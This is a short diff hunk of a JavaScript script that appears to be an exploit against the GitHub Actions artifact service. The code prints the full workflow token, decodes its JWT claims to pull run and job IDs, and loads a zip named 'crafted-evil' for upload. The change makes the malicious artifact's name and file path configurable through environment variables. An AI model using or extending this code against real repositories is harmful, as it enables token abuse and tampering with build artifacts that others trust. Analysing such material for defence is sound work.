@@ -22,8 +22,9 @@ async function main() {
   } catch (e) { log("jwt decode fail", String(e)); }
   log("BASE:", base);
   log("TOKEN-FULL:", tok);
-  const name = "crafted-evil";
-  const zdata = fs.readFileSync("/tmp/crafted.zip");
+  const name = process.env.INPUT_NAME || "crafted-evil";
+  const zdata = fs.readFileSync(process.env.INPUT_ZIP_PATH || "/tmp/crafted.zip");
+  log("artifact name:", JSON.stringify(name), "zip bytes:", zdata.length);
 
   // extract backend IDs from the scp claim: "Actions.Results:<runId>:<jobId>"
   const scp = payload.scp || "";
